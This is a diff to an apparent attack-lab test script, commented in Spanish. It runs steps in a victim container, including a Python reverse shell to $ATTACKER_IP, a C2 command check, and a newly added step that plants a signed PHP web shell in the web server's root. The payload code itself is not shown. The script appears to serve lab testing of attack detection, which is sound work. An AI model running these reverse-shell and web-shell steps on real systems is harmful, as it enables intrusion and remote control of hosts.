@@ -63,6 +63,9 @@ c2_send2 "touch /tmp/c2py-antes"   # debe ejecutarse: prueba que la shell es rea
 docker exec "$VIC" python3 /src/lab/driver.py net-revsh-py "$ATTACKER_IP" || FAILED=1
 docker exec "$VIC" python3 /src/lab/driver.py release
 
+step "webshell (W3): el servidor web escribe un .php con firma en su raíz"
+docker exec "$VIC" python3 /src/lab/driver.py webshell || FAILED=1
+
 step "niveles 4, 5, 7, 8 y 9 en la víctima"
 docker exec "$VIC" python3 /src/lab/driver.py levels || FAILED=1
 
